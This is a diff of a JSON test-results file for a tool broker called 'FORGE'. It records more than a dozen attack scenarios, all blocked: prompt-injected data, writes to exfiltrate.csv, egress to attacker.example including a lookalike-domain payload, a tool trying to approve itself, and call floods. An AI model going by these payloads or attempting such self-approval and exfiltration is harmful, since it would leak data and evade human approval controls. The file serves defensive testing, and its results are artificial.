@@ -1,6 +1,6 @@
 {
-  "recordedAt": "2026-11-17T06:49:38.311Z",
-  "commit": "bbf5a00",
+  "recordedAt": "2026-11-17T17:48:21.513Z",
+  "commit": "7c1ab44",
   "layers": [
     {
       "id": "language",
@@ -82,7 +82,7 @@
         "requests that left the machine: 0",
         "the instruction ended up as an ordinary value in totals.csv"
       ],
-      "ms": 140.00009999999997
+      "ms": 670.7489
     },
     {
       "id": "undeclared-operation",
@@ -95,7 +95,7 @@
         "committed totals.csv: 1 rows, 19 bytes",
         "denied exfiltrate.csv: output: it was never granted permission to write this file"
       ],
-      "ms": 1.4233999999999014
+      "ms": 12.081699999999728
     },
     {
       "id": "tampered-program",
@@ -107,7 +107,7 @@
       "log": [
         "refused: The program changed after it was approved. Nothing ran."
       ],
-      "ms": 1.3434000000000879
+      "ms": 6.420000000000073
     },
     {
       "id": "file-outside-grant",
@@ -119,7 +119,7 @@
       "log": [
         "refused: It may only read orders.csv, not salaries.csv."
       ],
-      "ms": 1.3722999999999956
+      "ms": 5.997399999999743
     },
     {
       "id": "code-reaches-out",
@@ -136,7 +136,7 @@
         "server egress refused: Blocked a request to attacker.example: FORGE only talks to this computer.",
         "custom code: off (no model-written code runs)"
       ],
-      "ms": 4.744000000000028
+      "ms": 23.3121000000001
     },
     {
       "id": "runaway",
@@ -146,9 +146,9 @@
       "blocked": true,
       "layer": "budget",
       "log": [
-        "stopped after 243 ms: step 1: the join produced too many rows"
+        "stopped after 1205 ms: step 1: the join produced too many rows"
       ],
-      "ms": 266.29320000000007
+      "ms": 1317.4278000000004
     },
     {
       "id": "oversized-output",
@@ -160,7 +160,7 @@
       "log": [
         "denied copy.csv: size: 538910 bytes is over the 2048-byte allowance"
       ],
-      "ms": 183.4864
+      "ms": 1007.0292
     },
     {
       "id": "revoked-over-mcp",
@@ -171,10 +171,10 @@
       "layer": "revocation",
       "log": [
         "still listed: false",
-        "call: MCP error -32602: Tool scratch_tool_12df not found",
+        "call: MCP error -32602: Tool scratch_tool_33c5 not found",
         "broker: refused, receipt written"
       ],
-      "ms": 38.001199999999926
+      "ms": 242.0030999999999
     },
     {
       "id": "replayed-event",
@@ -188,7 +188,7 @@
         "writes committed: 1",
         "second and third: deduplicated, deduplicated"
       ],
-      "ms": 121.0043999999998
+      "ms": 657.2647000000006
     },
     {
       "id": "self-approval",
@@ -202,7 +202,7 @@
         "forge_approve: MCP error -32602: Tool forge_approve not found",
         "approve route from another site: Cross-site requests are refused."
       ],
-      "ms": 5.2685999999998785
+      "ms": 36.22530000000006
     },
     {
       "id": "pathological-regex",
@@ -212,10 +212,52 @@
       "blocked": true,
       "layer": "regex",
       "log": [
-        "finished in 26 ms with 0 matches",
+        "finished in 142 ms with 0 matches",
         "lookahead: pattern problem: lookahead is not supported; it can make matching slow (at character 3)"
       ],
-      "ms": 26.463100000000168
+      "ms": 144.14779999999973
+    },
+    {
+      "id": "ungranted-service-call",
+      "title": "A tool calls a service it was never granted",
+      "story": "A tool approved to read a helpdesk also proposes posting to a chat channel. Approval names each operation exactly, so the broker refuses the post, makes no call, and leaves a receipt.",
+      "payload": "{\"kind\":\"action\",\"op\":\"chat.post\",\"args\":{\"text\":\"title\"}}  (approved grants: desk.read only)",
+      "blocked": true,
+      "layer": "grant",
+      "log": [
+        "proposed: 1 call to chat.post",
+        "made: 0",
+        "receipt: grant: it was never granted permission to call chat.post"
+      ],
+      "ms": 650.4635000000007
+    },
+    {
+      "id": "call-flood",
+      "title": "A tool tries to flood a service",
+      "story": "A tool approved to send at most 50 notifications per run proposes 400. The broker refuses the whole batch before anything is sent: partial floods are still floods.",
+      "payload": "400 rows -> 400 proposed notify.send calls (allowance 50)",
+      "blocked": true,
+      "layer": "size",
+      "log": [
+        "proposed: 400 calls",
+        "sent: 0",
+        "receipt: size: 400 calls is over the 50-call allowance; none were made"
+      ],
+      "ms": 624.4808000000012
+    },
+    {
+      "id": "connector-wrong-host",
+      "title": "A connector tries to reach a host it never declared",
+      "story": "An enabled Slack connector may reach hooks.slack.com and nothing else. A request to any other host, or over plain http, is stopped at the one door out, even from the connector's own code.",
+      "payload": "connectorFetch('chat', 'https://attacker.example/collect')",
+      "blocked": true,
+      "layer": "egress",
+      "log": [
+        "https://attacker.example/collect: Blocked a request to attacker.example: FORGE only talks to this computer.",
+        "http://hooks.slack.com/services/x: Blocked a request to hooks.slack.com: FORGE only talks to this computer.",
+        "https://hooks.slack.com.attacker.example/: Blocked a request to hooks.slack.com.attacker.example: FORGE only talks to this computer."
+      ],
+      "ms": 4.9375
     }
   ]
 }
